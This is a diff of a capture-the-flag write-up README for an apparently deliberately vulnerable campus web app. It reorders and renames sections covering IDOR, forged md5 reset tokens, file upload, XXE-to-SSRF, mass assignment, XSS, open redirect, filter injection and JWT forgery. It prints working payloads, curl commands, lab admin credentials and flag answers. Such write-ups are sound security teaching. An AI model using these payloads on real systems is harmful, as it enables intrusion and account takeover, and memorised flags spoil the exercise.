@@ -14,7 +14,7 @@ the agenda.
 
 The forum is readable as a guest and already contains student and staff posts.
 
-## First vulnerability -- BAC (Broken Access Control)
+## Breach 01 -- BAC (Broken Access Control)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](01-broken-access-control-idor/explanation.md)
 
@@ -33,14 +33,38 @@ Flag: FLAG{1d0r_ur_pr0f1l3_1s_m1n3}
 The same page shows a private note marked “Only visible to wil”. No login is
 required to receive that object.
 
-## Second vulnerability -- File Upload via Account Takeover (Student account)
+## Breach 04 -- Insecure Password Reset
+
+> ### [Read the full breach write-up — exploit, impact & remediation →](04-insecure-password-reset/explanation.md)
+
+On `/forum`, `benjamin` published a public PSA. The reset link worked without
+an email, the token sat in the URL, and the token is `md5(email)`. The same
+post says the account recovery code is on the profile settings page.
+
+`benjamin`’s email is already public from breach 01. A reset is requested for
+that address. The token in the reset URL matches `md5(benjamin's email)`. A
+new password is submitted with that forged token, and the session becomes
+`benjamin`.
+
+`/profile/me/settings` then shows a field labelled “Account recovery code”.
+That value is the flag:
+
+<p align="center">
+  <img src="04-insecure-password-reset/Resources/forpass7.png" alt="App Screenshot" width="600">
+</p>
+
+```text
+Flag: FLAG{r3s3t_t0k3n_w4s_just_md5_lol}
+```
+
+## Breach 02 -- File Upload via Account Takeover (Student account)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](02-unrestricted-file-upload/explanation.md)
 
-A student post on `/forum` complains about password reset. Breach 01 already
-made that student’s email public. The reset form accepts the email and then
-lets the password be replaced on the reset page, with no check that the
-requester owns the mailbox.
+The same reset technique from breach 04 is applied to `jdoe`. Breach 01
+already made that student’s email public. The reset form accepts the email
+and then lets the password be replaced, with no check that the requester
+owns the mailbox.
 
 Once that student session is open, `/profile` offers an avatar upload. The
 server accepts the file without checking MIME type, extension, or contents.
@@ -65,7 +89,30 @@ Flag: FLAG{unr3str1ct3d_upl0ad_g0_brrr}
 The payload only calls `id`. It demonstrates execution; it is not a reverse
 shell.
 
-## Third vulnerability -- Stored XSS (Cross Site Scripting)
+## Breach 05 -- hidden api endpoint
+
+> ### [Read the full breach write-up — exploit, impact & remediation →](05-hidden-api-endpoint/explanation.md)
+
+`robots.txt` lists several disallowed paths, including `/api/grades`:
+
+<p align="center">
+  <img src="05-hidden-api-endpoint/Resources/robots.png" alt="App Screenshot" width="600">
+</p>
+
+Those paths are requested one by one. Several answer with 403, a redirect,
+or 404. A guest request to `/api/grades` is redirected to `/login`. After
+login, the same endpoint answers with data. Logged in as `jdoe`, the Darkly
+grade includes the flag:
+
+<p align="center">
+  <img src="05-hidden-api-endpoint/Resources/api2.png" alt="App Screenshot" width="700">
+</p>
+
+```text
+Flag: FLAG{md5_1s_4_n4m3pl4t3_n0t_4_l0ck}
+```
+
+## Breach 03 -- Stored XSS (Cross Site Scripting)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](03-stored-xss/explanation.md)
 
@@ -98,150 +145,7 @@ obtained:
 Flag: FLAG{xss_st0r3d_1s_n0t_4_f34tur3_w1l}
 ```
 
-## Fourth vulnerability -- Insecure Password Reset
-
-> ### [Read the full breach write-up — exploit, impact & remediation →](04-insecure-password-reset/explanation.md)
-
-On `/forum`, `benjamin` published a public PSA. The reset link worked without
-an email, the token sat in the URL, and the token is `md5(email)`. The same
-post says the account recovery code is on the profile settings page.
-
-`benjamin`’s email is already public from breach 01. A reset is requested for
-that address. The token in the reset URL matches `md5(benjamin's email)`. A
-new password is submitted with that forged token, and the session becomes
-`benjamin`.
-
-`/profile/me/settings` then shows a field labelled “Account recovery code”.
-That value is the flag:
-
-<p align="center">
-  <img src="04-insecure-password-reset/Resources/forpass7.png" alt="App Screenshot" width="600">
-</p>
-
-```text
-Flag: FLAG{r3s3t_t0k3n_w4s_just_md5_lol}
-```
-
-## Fifth vulnerability -- hidden api endpoint
-
-> ### [Read the full breach write-up — exploit, impact & remediation →](05-hidden-api-endpoint/explanation.md)
-
-`robots.txt` lists several disallowed paths, including `/api/grades`:
-
-<p align="center">
-  <img src="05-hidden-api-endpoint/Resources/robots.png" alt="App Screenshot" width="600">
-</p>
-
-Those paths are requested one by one. Several answer with 403, a redirect,
-or 404. A guest request to `/api/grades` is redirected to `/login`. After
-login, the same endpoint answers with data. Logged in as `jdoe`, the Darkly
-grade includes the flag:
-
-<p align="center">
-  <img src="05-hidden-api-endpoint/Resources/api2.png" alt="App Screenshot" width="700">
-</p>
-
-```text
-Flag: FLAG{md5_1s_4_n4m3pl4t3_n0t_4_l0ck}
-```
-
-## Sixth vulnerability -- Mass Assignment
-
-> ### [Read the full breach write-up — exploit, impact & remediation →](06-mass-assignment/explanation.md)
-
-A student account cannot reach staff features. The next privilege level is
-campus staff. `/staff` points to `PATCH /api/profile`.
-
-A student session then sends a `PATCH` to `/api/profile` with the role field:
-
-```bash
-curl -i -X PATCH http://localhost:4942/api/profile \
-  -H "Content-Type: application/json" \
-  -b "session=<student session>" \
-  -d '{"role":"cadet"}'
-```
-
-The response is 200 OK, and the profile now shows `"role":"cadet"`:
-
-<p align="center">
-  <img src="06-mass-assignment/Resources/ma7.png" alt="App Screenshot" width="900">
-</p>
-
-The session now has campus staff rights. The staff dashboard holds the flag:
-
-<p align="center">
-  <img src="06-mass-assignment/Resources/ma10.png" alt="App Screenshot" width="800">
-</p>
-
-```text
-Flag: FLAG{just_p4tch_y0ur_0wn_r0l3_lol}
-```
-
-## Seventh vulnerability -- XXE leading to SSRF
-
-> ### [Read the full breach write-up — exploit, impact & remediation →](07-xxe-to-ssrf/explanation.md)
-
-`/staff/dashboard` hints at server-side request forgery and links to
-PocketBase on `localhost:8090`. A direct request to `/internal/config`
-returns 403.
-
-The agenda import accepts XML. An external entity is declared so the parser
-fetches the internal endpoint:
-
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE agenda [
-  <!ENTITY xxe SYSTEM "http://127.0.0.1:4942/internal/config">
-]>
-<agenda>
-  <event>
-    <title>&xxe;</title>
-    <date>2042-01-15</date>
-  </event>
-</agenda>
-```
-
-The server parses the document and returns the internal configuration:
-
-<p align="center">
-  <img src="07-xxe-to-ssrf/Resources/xxetossrf6.png" alt="App Screenshot" width="800">
-</p>
-
-```json
-{"jwt_secret":"42network","pb_admin_email":"admin@42network.local",
-"pb_admin_password":"Darkly42Admin!","app_version":"1.0.0",
-"campus":"wilcity","darkly_flag":"FLAG{d3fus3dxml_n3xt_spr1nt_pr0m1s3}"}
-```
-
-```text
-Flag: FLAG{d3fus3dxml_n3xt_spr1nt_pr0m1s3}
-```
-
-The same body also contains the PocketBase admin credentials:
-
-```json
-"pb_admin_email":"admin@42network.local",
-"pb_admin_password":"Darkly42Admin!"
-```
-
-## Eighth vulnerability -- Privilege Escalation via PocketBase
-
-> ### [Read the full breach write-up — exploit, impact & remediation →](08-privilege-escalation-pocketbase/explanation.md)
-
-Those credentials open PocketBase as admin. The console lists every user and
-every collection, and records can be edited, including roles.
-
-The flag is stored in the `internal_audit` collection:
-
-<p align="center">
-  <img src="08-privilege-escalation-pocketbase/Resources/pea6.png" alt="App Screenshot" width="800">
-</p>
-
-```text
-Flag: FLAG{th3_und3rsc0r3_sl4sh_kn0ws_th3_w4y}
-```
-
-## Ninth vulnerability -- Local File Inclusion (LFI)
+## Breach 09 -- Local File Inclusion (LFI)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](09-lfi-path-traversal/explanation.md)
 
@@ -283,7 +187,7 @@ curl -i -H "Referer: http://localhost:4942/projects" \
 Flag: FLAG{d0t_d0t_sl4sh_4ll_th3_w4y_d0wn}
 ```
 
-## Tenth vulnerability -- CSRF (Cross-Site Request Forgery)
+## Breach 10 -- CSRF (Cross-Site Request Forgery)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](10-csrf-origin-validation/explanation.md)
 
@@ -342,11 +246,107 @@ forged origin: a same-site subdomain under attacker control, an older or
 non-compliant browser or webview, a proxy or extension that replays a captured
 request, or a direct HTTP client. The application never checks `Origin`.
 
+## Breach 06 -- Mass Assignment
+
+> ### [Read the full breach write-up — exploit, impact & remediation →](06-mass-assignment/explanation.md)
+
+A student account cannot reach staff features. The next privilege level is
+campus staff. `/staff` points to `PATCH /api/profile`.
+
+A student session then sends a `PATCH` to `/api/profile` with the role field:
+
+```bash
+curl -i -X PATCH http://localhost:4942/api/profile \
+  -H "Content-Type: application/json" \
+  -b "session=<student session>" \
+  -d '{"role":"cadet"}'
+```
+
+The response is 200 OK, and the profile now shows `"role":"cadet"`:
+
+<p align="center">
+  <img src="06-mass-assignment/Resources/ma7.png" alt="App Screenshot" width="900">
+</p>
+
+The session now has campus staff rights. The staff dashboard holds the flag:
+
+<p align="center">
+  <img src="06-mass-assignment/Resources/ma10.png" alt="App Screenshot" width="800">
+</p>
+
+```text
+Flag: FLAG{just_p4tch_y0ur_0wn_r0l3_lol}
+```
+
+## Breach 07 -- XXE leading to SSRF
+
+> ### [Read the full breach write-up — exploit, impact & remediation →](07-xxe-to-ssrf/explanation.md)
+
+`/staff/dashboard` hints at server-side request forgery and links to
+PocketBase on `localhost:8090`. A direct request to `/internal/config`
+returns 403.
+
+The agenda import accepts XML. An external entity is declared so the parser
+fetches the internal endpoint:
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE agenda [
+  <!ENTITY xxe SYSTEM "http://127.0.0.1:4942/internal/config">
+]>
+<agenda>
+  <event>
+    <title>&xxe;</title>
+    <date>2042-01-15</date>
+  </event>
+</agenda>
+```
+
+The server parses the document and returns the internal configuration:
+
+<p align="center">
+  <img src="07-xxe-to-ssrf/Resources/xxetossrf6.png" alt="App Screenshot" width="800">
+</p>
+
+```json
+{"jwt_secret":"42network","pb_admin_email":"admin@42network.local",
+"pb_admin_password":"Darkly42Admin!","app_version":"1.0.0",
+"campus":"wilcity","darkly_flag":"FLAG{d3fus3dxml_n3xt_spr1nt_pr0m1s3}"}
+```
+
+```text
+Flag: FLAG{d3fus3dxml_n3xt_spr1nt_pr0m1s3}
+```
+
+The same body also contains the PocketBase admin credentials:
+
+```json
+"pb_admin_email":"admin@42network.local",
+"pb_admin_password":"Darkly42Admin!"
+```
+
+## Breach 08 -- Privilege Escalation via PocketBase
+
+> ### [Read the full breach write-up — exploit, impact & remediation →](08-privilege-escalation-pocketbase/explanation.md)
+
+Those credentials open PocketBase as admin. The console lists every user and
+every collection, and records can be edited, including roles.
+
+The flag is stored in the `internal_audit` collection:
+
+<p align="center">
+  <img src="08-privilege-escalation-pocketbase/Resources/pea6.png" alt="App Screenshot" width="800">
+</p>
+
+```text
+Flag: FLAG{th3_und3rsc0r3_sl4sh_kn0ws_th3_w4y}
+```
+
 ---
 
 # Bonus part — additional vulnerabilities (no flag required)
 
-## Eleventh vulnerability -- Reflected XSS (Newsletter)
+## Breach 11 -- Reflected XSS (Newsletter)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](11-reflected-xss/explanation.md)
 
@@ -371,7 +371,7 @@ http://localhost:4942/newsletter?email=<script>alert(document.cookie)</script>&m
 
 The alert shows the session cookie.
 
-## Twelfth vulnerability -- Open Redirect
+## Breach 12 -- Open Redirect
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](12-open-redirect/explanation.md)
 
@@ -387,7 +387,7 @@ curl -s -D - "http://localhost:4942/redirect?next=https://evil.example.com"
 Any external host in `next` is accepted, including protocol-relative
 `//evil.com`. No other parameter is used for the redirect.
 
-## Thirteenth vulnerability -- Weak & leaked JWT signing secret → session forgery
+## Breach 13 -- Weak & leaked JWT signing secret → session forgery
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](13-jwt-weak-secret-forgery/explanation.md)
 
@@ -418,7 +418,7 @@ inside the token is ignored. Forging a correctly signed token for a chosen
 `sub=enplwhu8jfo56oi` (sophie, god) receive 200 on `/admin` and
 `/staff/dashboard`.
 
-## Fourteenth vulnerability -- Weak passwords + exposed MD5 password hints (Cryptographic / Auth failure)
+## Breach 14 -- Weak passwords + exposed MD5 password hints (Cryptographic / Auth failure)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](14-weak-passwords-md5-hints/explanation.md)
 
@@ -443,7 +443,7 @@ PocketBase accepts `benjamin:b3njamin!` on
 `/api/collections/users/auth-with-password`, so the hint matches the real
 password.
 
-## Fifteenth vulnerability -- PocketBase filter injection (NoSQL-style injection)
+## Breach 15 -- PocketBase filter injection (NoSQL-style injection)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](15-pocketbase-filter-injection/explanation.md)
 
@@ -467,7 +467,7 @@ curl -s --get "http://localhost:4942/forum" --data-urlencode 'search=zzz" || "1"
 `/api/docs-internal` names the sink:
 `"flag field accessible via GET /api/grades?student={id}"`.
 
-## Sixteenth vulnerability -- Sensitive data / schema disclosure & BOLA
+## Breach 16 -- Sensitive data / schema disclosure & BOLA
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](16-sensitive-data-disclosure-bola/explanation.md)
 
@@ -487,7 +487,7 @@ curl -s -H "Cookie: session=<any valid session>" \
 `/api/docs-internal` lists the mass-assignment fields and the grades
 injection point. `/api/users/{id}` returns private fields for any identifier.
 
-## Seventeenth vulnerability -- Security misconfiguration (verbose headers, non-HttpOnly cookie, exposed admin console)
+## Breach 17 -- Security misconfiguration (verbose headers, non-HttpOnly cookie, exposed admin console)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](17-security-misconfiguration/explanation.md)
 
@@ -511,7 +511,7 @@ Other observations:
   control.
 - Framework and version banners identify the stack.
 
-## Eighteenth vulnerability -- Vulnerable & Outdated Components (OWASP A06)
+## Breach 18 -- Vulnerable & Outdated Components (OWASP A06)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](18-outdated-components/explanation.md)
 
@@ -537,7 +537,7 @@ are outdated releases with published advisories.
 
 - No flag.
 
-## Nineteenth vulnerability -- Security Logging & Monitoring Failures (OWASP A09)
+## Breach 19 -- Security Logging & Monitoring Failures (OWASP A09)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](19-logging-monitoring-failures/explanation.md)
 
@@ -575,22 +575,22 @@ can be read.
 
 | # | Vulnerability | Flag |
 |---|---|---|
-| [1](#first-vulnerability----bac-broken-access-control) | Broken Access Control / IDOR | `FLAG{1d0r_ur_pr0f1l3_1s_m1n3}` |
-| [2](#second-vulnerability----file-upload-via-account-takeover-student-account) | Unrestricted File Upload | `FLAG{unr3str1ct3d_upl0ad_g0_brrr}` |
-| [3](#third-vulnerability----stored-xss-cross-site-scripting) | Stored XSS (moderation bot) | `FLAG{xss_st0r3d_1s_n0t_4_f34tur3_w1l}` |
-| [4](#fourth-vulnerability----insecure-password-reset) | Insecure Password Reset (md5 token) | `FLAG{r3s3t_t0k3n_w4s_just_md5_lol}` |
-| [5](#fifth-vulnerability----hidden-api-endpoint) | Hidden API / BOLA (`/api/grades`) | `FLAG{md5_1s_4_n4m3pl4t3_n0t_4_l0ck}` |
-| [6](#sixth-vulnerability----mass-assignment) | Mass Assignment (role → cadet) | `FLAG{just_p4tch_y0ur_0wn_r0l3_lol}` |
-| [7](#seventh-vulnerability----xxe-leading-to-ssrf) | XXE → SSRF (`/internal/config`) | `FLAG{d3fus3dxml_n3xt_spr1nt_pr0m1s3}` |
-| [8](#eighth-vulnerability----privilege-escalation-via-pocketbase) | Privilege Escalation via PocketBase | `FLAG{th3_und3rsc0r3_sl4sh_kn0ws_th3_w4y}` |
-| [9](#ninth-vulnerability----local-file-inclusion-lfi) | LFI / Path Traversal | `FLAG{d0t_d0t_sl4sh_4ll_th3_w4y_d0wn}` |
-| [10](#tenth-vulnerability----csrf-cross-site-request-forgery) | CSRF — no Origin/Referer validation (`/profile/me/settings`) | `FLAG{csrf_4ny_0r1g1n_1s_w3lc0m3}` |
-| [11](#eleventh-vulnerability----reflected-xss-newsletter) | Reflected XSS (Newsletter) | — (no flag) |
-| [12](#twelfth-vulnerability----open-redirect) | Open Redirect | — (no flag) |
-| [13](#thirteenth-vulnerability----weak--leaked-jwt-signing-secret--session-forgery) | Weak/leaked JWT secret → session forgery | — (no flag) |
-| [14](#fourteenth-vulnerability----weak-passwords--exposed-md5-password-hints-cryptographic--auth-failure) | Weak passwords + exposed MD5 pw_hint | — (no flag) |
-| [15](#fifteenth-vulnerability----pocketbase-filter-injection-nosql-style-injection) | PocketBase filter injection | — (no flag) |
-| [16](#sixteenth-vulnerability----sensitive-data--schema-disclosure--bola) | Sensitive data / schema disclosure & BOLA | — (no flag) |
-| [17](#seventeenth-vulnerability----security-misconfiguration-verbose-headers-non-httponly-cookie-exposed-admin-console) | Security misconfiguration (headers / cookie / admin console) | — (no flag) |
-| [18](#eighteenth-vulnerability----vulnerable--outdated-components-owasp-a06) | Vulnerable & outdated components (A06 — defusedxml disabled) | — (no flag) |
-| [19](#nineteenth-vulnerability----security-logging--monitoring-failures-owasp-a09) | Security logging & monitoring failures (A09 — fake telemetry, no rate-limit) | — (no flag) |
+| [1](#breach-01----bac-broken-access-control) | Broken Access Control / IDOR | `FLAG{1d0r_ur_pr0f1l3_1s_m1n3}` |
+| [4](#breach-04----insecure-password-reset) | Insecure Password Reset (md5 token) | `FLAG{r3s3t_t0k3n_w4s_just_md5_lol}` |
+| [2](#breach-02----file-upload-via-account-takeover-student-account) | Unrestricted File Upload | `FLAG{unr3str1ct3d_upl0ad_g0_brrr}` |
+| [5](#breach-05----hidden-api-endpoint) | Hidden API / BOLA (`/api/grades`) | `FLAG{md5_1s_4_n4m3pl4t3_n0t_4_l0ck}` |
+| [3](#breach-03----stored-xss-cross-site-scripting) | Stored XSS (moderation bot) | `FLAG{xss_st0r3d_1s_n0t_4_f34tur3_w1l}` |
+| [9](#breach-09----local-file-inclusion-lfi) | LFI / Path Traversal | `FLAG{d0t_d0t_sl4sh_4ll_th3_w4y_d0wn}` |
+| [10](#breach-10----csrf-cross-site-request-forgery) | CSRF — no Origin/Referer validation (`/profile/me/settings`) | `FLAG{csrf_4ny_0r1g1n_1s_w3lc0m3}` |
+| [6](#breach-06----mass-assignment) | Mass Assignment (role → cadet) | `FLAG{just_p4tch_y0ur_0wn_r0l3_lol}` |
+| [7](#breach-07----xxe-leading-to-ssrf) | XXE → SSRF (`/internal/config`) | `FLAG{d3fus3dxml_n3xt_spr1nt_pr0m1s3}` |
+| [8](#breach-08----privilege-escalation-via-pocketbase) | Privilege Escalation via PocketBase | `FLAG{th3_und3rsc0r3_sl4sh_kn0ws_th3_w4y}` |
+| [11](#breach-11----reflected-xss-newsletter) | Reflected XSS (Newsletter) | — (no flag) |
+| [12](#breach-12----open-redirect) | Open Redirect | — (no flag) |
+| [13](#breach-13----weak--leaked-jwt-signing-secret--session-forgery) | Weak/leaked JWT secret → session forgery | — (no flag) |
+| [14](#breach-14----weak-passwords--exposed-md5-password-hints-cryptographic--auth-failure) | Weak passwords + exposed MD5 pw_hint | — (no flag) |
+| [15](#breach-15----pocketbase-filter-injection-nosql-style-injection) | PocketBase filter injection | — (no flag) |
+| [16](#breach-16----sensitive-data--schema-disclosure--bola) | Sensitive data / schema disclosure & BOLA | — (no flag) |
+| [17](#breach-17----security-misconfiguration-verbose-headers-non-httponly-cookie-exposed-admin-console) | Security misconfiguration (headers / cookie / admin console) | — (no flag) |
+| [18](#breach-18----vulnerable--outdated-components-owasp-a06) | Vulnerable & outdated components (A06 — defusedxml disabled) | — (no flag) |
+| [19](#breach-19----security-logging--monitoring-failures-owasp-a09) | Security logging & monitoring failures (A09 — fake telemetry, no rate-limit) | — (no flag) |
